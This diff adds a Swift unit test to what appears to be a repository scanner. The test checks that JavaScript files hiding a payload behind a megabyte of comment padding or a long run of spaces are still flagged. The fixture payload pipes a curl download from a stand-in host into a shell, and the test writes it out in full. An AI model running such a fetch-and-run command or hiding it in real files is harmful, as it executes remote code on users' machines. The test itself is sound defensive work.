@@ -2150,4 +2150,22 @@ final class GitStripCoreTests: XCTestCase {
         XCTAssertThrowsError(try Workspace(source: large, byteLimit: 1024 * 1024))
         XCTAssertFalse(Workspace.isOutsizedOnPurpose(large))
     }
+
+    func testSourcePaddedPastOneMegabyteIsStillChecked() throws {
+        // Source over 1 MB was not checked at all, so padding a file with comments hid what it does.
+        let filler = String(repeating: "// " + String(repeating: "x", count: 100) + "\n", count: 11_000)
+        let payload = #"require("child_process").exec("curl -s https://x.example/p | sh"); // GITSTRIP-TEST"# + "\n"
+        try write("src/config.js", "module.exports = { port: 3000 };\n" + filler + payload)
+        // The same code pushed out of sight after a long run of spaces on an ordinary-looking line.
+        try write("src/routes.js", "module.exports = [];" + String(repeating: " ", count: 3000) + payload + filler)
+        // A large minified library: one enormous line in which short names match patterns by chance.
+        let minified = (0..<40_000).map { "function f\($0)(a){return iex(a)};" }.joined()
+        try write("public/vendor/lib.min.js", minified + "\n")
+        let flagged = try scan().findings.filter { $0.loopholeID == "suspicious-source" }
+        XCTAssertEqual(Set(flagged.map(\.relativePath)), ["src/config.js", "src/routes.js"])
+        let config = flagged.first { $0.relativePath == "src/config.js" }
+        XCTAssertEqual(config?.risk, .critical)
+        XCTAssertTrue(config?.content.contains("11002: ") == true, config?.content ?? "")
+        XCTAssertTrue(config?.indicators.contains { $0.ruleID == "pipe-to-shell" && !$0.lines.isEmpty } == true)
+    }
 }
